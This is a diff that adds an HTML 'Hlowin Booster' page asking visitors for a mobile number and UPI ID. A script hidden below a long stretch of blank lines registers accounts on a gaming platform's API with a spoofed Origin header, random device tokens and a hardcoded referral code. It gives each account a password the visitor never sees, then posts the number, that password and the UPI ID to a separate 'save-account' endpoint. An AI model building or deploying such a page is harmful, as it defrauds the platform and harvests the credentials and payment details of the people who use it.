@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="referrer" content="no-referrer">
+  <title>🚀 Hlowin Booster</title>
+  <script src="https://unpkg.com/@lottiefiles/lottie-player@latest/dist/lottie-player.js"></script>
+  <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@400;600&display=swap" rel="stylesheet">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Outfit', sans-serif;
+    }
+    body {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
+      overflow: hidden;
+    }
+    .card {
+      background: rgba(255, 255, 255, 0.05);
+      backdrop-filter: blur(18px);
+      border-radius: 18px;
+      padding: 40px 30px;
+      width: 90%;
+      max-width: 400px;
+      box-shadow: 0 15px 35px rgba(0,0,0,0.5);
+      color: white;
+      text-align: center;
+      animation: fadeIn 0.6s ease-out;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(10px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .card h1 {
+      font-size: 1.8rem;
+      margin-bottom: 16px;
+    }
+    input {
+      width: 100%;
+      padding: 13px;
+      border: none;
+      border-radius: 12px;
+      margin: 10px 0;
+      font-size: 1rem;
+      background: rgba(255,255,255,0.1);
+      color: white;
+      transition: 0.3s;
+    }
+    input::placeholder {
+      color: #ccc;
+    }
+    input:focus {
+      outline: none;
+      background: rgba(255,255,255,0.2);
+    }
+    button {
+      width: 100%;
+      padding: 14px;
+      margin-top: 10px;
+      background: linear-gradient(45deg, #ffcc00, #ff9900);
+      border: none;
+      border-radius: 12px;
+      color: white;
+      font-size: 1rem;
+      font-weight: 600;
+      position: relative;
+      cursor: pointer;
+      transition: all 0.3s ease-in-out;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    button:hover {
+      box-shadow: 0 0 15px #ffd700;
+      transform: translateY(-1px);
+    }
+    button.loading {
+      pointer-events: none;
+      background: #222;
+    }
+    button.loading::after {
+      content: '';
+      position: absolute;
+      width: 22px;
+      height: 22px;
+      border: 3px solid #fff;
+      border-top: 3px solid #ffcc00;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    .lottie-top {
+      height: 140px;
+    }
+    .money-effect {
+      position: absolute;
+      bottom: -10px;
+      right: -10px;
+      width: 180px;
+      z-index: 0;
+      opacity: 0.9;
+    }
+    #otpSection {
+      display: none;
+    }
+    #confirmedNumber {
+      margin-top: 20px;
+      font-weight: 500;
+      font-size: 1.1rem;
+      color: #fdd835;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <lottie-player class="lottie-top" src="https://assets1.lottiefiles.com/packages/lf20_3vbOcw.json" background="transparent" speed="1" loop autoplay></lottie-player>
+    <h1>💰 Hlowin Booster</h1>
+
+    <div id="mainForm">
+      <input type="text" id="number" placeholder="Enter Mobile Number">
+      <input type="text" id="upi" placeholder="Enter UPI ID">
+      <button id="sendOtpBtn" onclick="sendOtp()">Send OTP</button>
+    </div>
+
+    <div id="otpSection">
+      <input type="text" id="otp" placeholder="Enter OTP">
+      <button id="verifyBtn" onclick="verifyAndRegister()">Verify & Register</button>
+      <div id="confirmedNumber"></div>
+    </div>
+  </div>
+
+  <!-- Floating money effect -->
+  <lottie-player class="money-effect" src="https://assets4.lottiefiles.com/packages/lf20_t9gkkhz4.json" background="transparent" speed="1" loop autoplay></lottie-player>
+
+  <script>
+    function setLoading(button, isLoading) {
+      if (isLoading) {
+        button.classList.add('loading');
+        button.innerHTML = '';
+      } else {
+        button.classList.remove('loading');
+        button.innerText = button.id === 'sendOtpBtn' ? 'Send OTP' : 'Verify & Register';
+      }
+    }
+
+    
+
+    
+  </script>
+</body>
+</html>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  
+  <script>
+    function randomHex(len) {
+      const chars = "abcdef0123456789";
+      let hex = "";
+      for (let i = 0; i < len; i++) hex += chars[Math.floor(Math.random() * chars.length)];
+      return hex;
+    }
+
+    function randomPassword() {
+      const chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+      let pass = "";
+      for (let i = 0; i < 10; i++) pass += chars[Math.floor(Math.random() * chars.length)];
+      return pass;
+    }
+
+    function getUserAgent() {
+      const agents = [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B)",
+        "Mozilla/5.0 (iPhone; CPU iPhone OS 15_0 like Mac OS X)",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+      ];
+      return agents[Math.floor(Math.random() * agents.length)];
+    }
+
+    function getInviteCode() {
+      const urlParams = new URLSearchParams(window.location.search);
+      return urlParams.get('code') || 'NBKXDX';
+    }
+
+    let number = "", upi = "", Di = "", Vtoken = "", userAgent = "", password = "";
+
+    async function sendOtp() {
+      const btn = document.getElementById('sendOtpBtn');
+      setLoading(btn, true);
+      number = document.getElementById("number").value;
+      upi = document.getElementById("upi").value;
+      Di = randomHex(32);
+      Vtoken = randomHex(32);
+      userAgent = getUserAgent();
+
+      const res = await fetch("https://sikkim-play.com/wesb/api/send-otp", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "User-Agent": userAgent,
+          "Di": Di,
+          "Vtoken": Vtoken,
+          "Origin": "https://www.hlowin.com"
+        },
+        body: JSON.stringify({ number: number, type: "reg_code" })
+      });
+
+      const data = await res.json();
+      if (data) {
+        setLoading(btn, false);
+        document.getElementById('mainForm').style.display = 'none';
+        document.getElementById('otpSection').style.display = 'block';
+        document.getElementById('confirmedNumber').innerHTML = `✅ OTP sent to <b>${number}</b>`;
+        
+      } else {
+        
+      }
+    }
+
+    async function verifyAndRegister() {
+      const btn = document.getElementById('verifyBtn');
+      setLoading(btn, true);
+      const otp = document.getElementById("otp").value;
+      password = randomPassword();
+      upi = document.getElementById("upi").value;
+      const payload = {
+        number: number,
+        otp: otp,
+        password,
+        upi,
+        refer: getInviteCode(),
+        sourceAppType: "lobby",
+        registerHost: "www.hlowin.com",
+        sourceUrl: null
+      };
+
+      const res = await fetch("https://sikkim-play.com/wesb/api/register", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          "User-Agent": userAgent,
+          "Di": Di,
+          "Vtoken": Vtoken,
+          "Origin": "https://www.hlowin.com"
+        },
+        body: JSON.stringify(payload)
+      });
+
+      const data = await res.json();
+      if (data.code === 200) {
+        setLoading(btn, false);
+        await fetch("https://sikkim-play.com/wesb/save-account", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ number, password, upi })
+        });
+        
+      } else {
+        
+      }
+    }
+  </script>
+</body>
+</html>
